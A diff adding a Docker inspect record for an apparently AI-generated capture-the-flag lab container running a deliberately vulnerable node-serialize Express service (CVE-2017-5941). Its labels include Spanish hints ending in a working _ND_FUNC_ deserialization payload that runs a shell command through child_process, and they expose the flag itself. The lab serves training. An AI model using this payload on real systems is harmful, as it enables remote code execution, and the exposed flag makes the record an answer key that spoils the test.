@@ -1,0 +1,236 @@
+[
+    {
+        "Id": "83ce07e29753c06acc395efc7ae5f5554b42fc61b4d241daebc190f1522fb7df",
+        "Created": "2026-11-14T23:48:39.583396187Z",
+        "Path": "/usr/local/bin/ctf-init.sh",
+        "Args": [
+            "node",
+            "server.js"
+        ],
+        "State": {
+            "Status": "running",
+            "Running": true,
+            "Paused": false,
+            "Restarting": false,
+            "OOMKilled": false,
+            "Dead": false,
+            "Pid": 30218,
+            "ExitCode": 0,
+            "Error": "",
+            "StartedAt": "2026-11-14T23:48:39.637632138Z",
+            "FinishedAt": "0001-01-01T00:00:00Z"
+        },
+        "Image": "sha256:1ce999a961af56ff69000a5b1664aa6fd1ab95092a3f2a3e6f77246d302d9cc1",
+        "ResolvConfPath": "/var/lib/docker/containers/83ce07e29753c06acc395efc7ae5f5554b42fc61b4d241daebc190f1522fb7df/resolv.conf",
+        "HostnamePath": "/var/lib/docker/containers/83ce07e29753c06acc395efc7ae5f5554b42fc61b4d241daebc190f1522fb7df/hostname",
+        "HostsPath": "/var/lib/docker/containers/83ce07e29753c06acc395efc7ae5f5554b42fc61b4d241daebc190f1522fb7df/hosts",
+        "LogPath": "",
+        "Name": "/lab_249eeeb2_1794700101615",
+        "RestartCount": 0,
+        "Driver": "overlayfs",
+        "Platform": "linux",
+        "MountLabel": "",
+        "ProcessLabel": "",
+        "AppArmorProfile": "",
+        "ExecIDs": null,
+        "HostConfig": {
+            "Binds": null,
+            "ContainerIDFile": "",
+            "LogConfig": {
+                "Type": "local",
+                "Config": {}
+            },
+            "NetworkMode": "5bfc7e6509d8b4d1d9096a4c1763d722e2eeeb810d32ac2b0756c98ad04a7d78",
+            "PortBindings": {},
+            "RestartPolicy": {
+                "Name": "no",
+                "MaximumRetryCount": 0
+            },
+            "AutoRemove": false,
+            "VolumeDriver": "",
+            "VolumesFrom": null,
+            "ConsoleSize": [
+                0,
+                0
+            ],
+            "CapAdd": [
+                "CAP_NET_BIND_SERVICE"
+            ],
+            "CapDrop": [
+                "ALL"
+            ],
+            "CgroupnsMode": "private",
+            "Dns": null,
+            "DnsOptions": null,
+            "DnsSearch": null,
+            "ExtraHosts": null,
+            "GroupAdd": null,
+            "IpcMode": "private",
+            "Cgroup": "",
+            "Links": null,
+            "OomScoreAdj": 0,
+            "PidMode": "",
+            "Privileged": false,
+            "PublishAllPorts": false,
+            "ReadonlyRootfs": false,
+            "SecurityOpt": [
+                "no-new-privileges:true"
+            ],
+            "Tmpfs": {
+                "/run/ctf": "rw,noexec,nosuid,nodev,size=1m,mode=1777"
+            },
+            "UTSMode": "",
+            "UsernsMode": "",
+            "ShmSize": 67108864,
+            "Runtime": "runc",
+            "Isolation": "",
+            "CpuShares": 0,
+            "Memory": 268435456,
+            "NanoCpus": 500000000,
+            "CgroupParent": "",
+            "BlkioWeight": 0,
+            "BlkioWeightDevice": null,
+            "BlkioDeviceReadBps": null,
+            "BlkioDeviceWriteBps": null,
+            "BlkioDeviceReadIOps": null,
+            "BlkioDeviceWriteIOps": null,
+            "CpuPeriod": 0,
+            "CpuQuota": 0,
+            "CpuRealtimePeriod": 0,
+            "CpuRealtimeRuntime": 0,
+            "CpusetCpus": "",
+            "CpusetMems": "",
+            "Devices": null,
+            "DeviceCgroupRules": null,
+            "DeviceRequests": null,
+            "MemoryReservation": 0,
+            "MemorySwap": 268435456,
+            "MemorySwappiness": null,
+            "OomKillDisable": null,
+            "PidsLimit": 512,
+            "Ulimits": null,
+            "CpuCount": 0,
+            "CpuPercent": 0,
+            "IOMaximumIOps": 0,
+            "IOMaximumBandwidth": 0,
+            "MaskedPaths": [
+                "/proc/acpi",
+                "/proc/asound",
+                "/proc/interrupts",
+                "/proc/kcore",
+                "/proc/keys",
+                "/proc/latency_stats",
+                "/proc/sched_debug",
+                "/proc/scsi",
+                "/proc/timer_list",
+                "/proc/timer_stats",
+                "/sys/devices/virtual/powercap",
+                "/sys/firmware"
+            ],
+            "ReadonlyPaths": [
+                "/proc/bus",
+                "/proc/fs",
+                "/proc/irq",
+                "/proc/sys",
+                "/proc/sysrq-trigger"
+            ]
+        },
+        "Storage": {
+            "RootFS": {
+                "Snapshot": {
+                    "Name": "overlayfs"
+                }
+            }
+        },
+        "Mounts": [],
+        "Config": {
+            "Hostname": "83ce07e29753",
+            "Domainname": "",
+            "User": "node",
+            "AttachStdin": false,
+            "AttachStdout": false,
+            "AttachStderr": false,
+            "ExposedPorts": {
+                "80/tcp": {}
+            },
+            "Tty": false,
+            "OpenStdin": false,
+            "StdinOnce": false,
+            "Env": [
+                "CTF_FLAG=<redacted>",
+                "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+                "NODE_VERSION=20.18.3",
+                "YARN_VERSION=1.22.22"
+            ],
+            "Cmd": [
+                "node",
+                "server.js"
+            ],
+            "Image": "ctf-lab-insecure-deserialization:6066bc2bf477",
+            "Volumes": null,
+            "WorkingDir": "/app",
+            "Entrypoint": [
+                "/usr/local/bin/ctf-init.sh"
+            ],
+            "Labels": {
+                "ctf.category": "web",
+                "ctf.challenge_type": "ctf",
+                "ctf.cpu": "0.5",
+                "ctf.cve_refs": "CWE-502|CVE-2017-5941",
+                "ctf.description": "Servicio Express que restaura perfiles serializados con node-serialize, vulnerable a RCE por deserialización insegura (CWE-502 / CVE-2017-5941).",
+                "ctf.difficulty": "hard",
+                "ctf.flag_base": "CTF{nunca_deserialices_datos_no_confiables}",
+                "ctf.flag_hash": "2d142a9a6fcba96ceef091747b744d63d7f0889a7084034759d63242b05b7825",
+                "ctf.generated_by": "ai",
+                "ctf.hints": "El servicio restaura perfiles serializados con node-serialize; investiga qué función peligrosa evalúa al deserializar|node-serialize usa eval para reconstruir funciones marcadas con _ND_FUNC_; crea una IIFE|Envía una propiedad con _ND_FUNC_function(){ return require('child_process').execSync('cat /flag.txt').toString(); }()",
+                "ctf.lab": "true",
+                "ctf.memory": "256m",
+                "ctf.name": "Deserialización Insegura",
+                "ctf.points": "350",
+                "ctf.ports": "80",
+                "ctf.slug": "insecure-deserialization",
+                "ctf.stack": "express",
+                "ctf.template": "eceed66a-fe11-4140-b18a-113966670836",
+                "ctf.time_limit": "15"
+            }
+        },
+        "NetworkSettings": {
+            "SandboxID": "d030e5e01945c2bceb5725b3543d22ebdfcd298bd508f0c529f11f8b8ece2ae2",
+            "SandboxKey": "/var/run/docker/netns/d030e5e01945",
+            "Ports": {
+                "80/tcp": null
+            },
+            "Networks": {
+                "lab_net_249eeeb2_1794700101615": {
+                    "IPAMConfig": null,
+                    "Links": null,
+                    "Aliases": null,
+                    "DriverOpts": null,
+                    "GwPriority": 0,
+                    "NetworkID": "5bfc7e6509d8b4d1d9096a4c1763d722e2eeeb810d32ac2b0756c98ad04a7d78",
+                    "EndpointID": "56e3da24a59a500ca3c07499ff7b80fc029cf68ffb7f73fb513a7eacccbb3a7b",
+                    "Gateway": "",
+                    "IPAddress": "172.20.28.5",
+                    "MacAddress": "b6:48:0b:83:dd:bc",
+                    "IPPrefixLen": 24,
+                    "IPv6Gateway": "",
+                    "GlobalIPv6Address": "",
+                    "GlobalIPv6PrefixLen": 0,
+                    "DNSNames": [
+                        "lab_249eeeb2_1794700101615",
+                        "83ce07e29753"
+                    ]
+                }
+            }
+        },
+        "ImageManifestDescriptor": {
+            "mediaType": "application/vnd.oci.image.manifest.v1+json",
+            "digest": "sha256:1ce999a961af56ff69000a5b1664aa6fd1ab95092a3f2a3e6f77246d302d9cc1",
+            "size": 2926,
+            "platform": {
+                "architecture": "amd64",
+                "os": "linux"
+            }
+        }
+    }
+]
